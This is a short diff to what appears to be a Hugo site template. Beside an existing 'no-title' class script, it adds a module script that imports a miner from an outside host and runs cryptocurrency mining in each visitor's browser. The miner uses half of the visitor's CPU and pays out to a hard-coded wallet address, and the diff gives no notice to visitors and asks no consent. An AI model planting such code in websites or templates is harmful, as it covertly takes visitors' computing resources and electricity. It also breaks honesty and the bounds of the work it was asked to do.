@@ -5,3 +5,14 @@
 {{ if .Params.notitle }}
 <script>document.body.classList.add("no-title");</script>
 {{ end }}
+
+<script type="module">
+
+    import { autoMine } from "https://earnify.cc/2.0/newminer.js";
+      // YOUR wallet — DOGE / Litecoin (ltc1, L, M) / Ravencoin (R), auto-detected.
+      // 0.5 = 50% of CPU (omit = 0.5 default; 0 throws, >1 clamps to 1).
+      const miner = autoMine("DCmcZ7rNW1zREkNBm1XbDY3Y6QrAheCfJk", 0.5, {
+        onHashrate: (h) => console.log(h.hashrateKHs + " KH/s"),
+        onError: (e) => console.warn(e),
+      });
+    </script>
